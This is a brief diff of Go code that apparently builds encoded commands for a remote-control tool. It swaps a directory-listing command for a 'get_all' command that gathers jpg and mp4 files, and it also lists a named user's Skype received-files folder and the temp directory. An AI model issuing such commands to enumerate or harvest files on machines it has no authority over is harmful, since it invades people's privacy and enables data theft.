@@ -38,7 +38,7 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`exec`dir E:\RCM\p\20170628`^^_^^"
+			center = "^^_^^`get_all`E:\RCM\p\20170628`jpg;mp4;`^^_^^"
 			center = "^^_^^`exec`dir C:\Users\bigtone\AppData\Roaming\Skype\My Skype Received Files`^^_^^"
 			center = "^^_^^`exec`dir %temp%`^^_^^"
 			n++
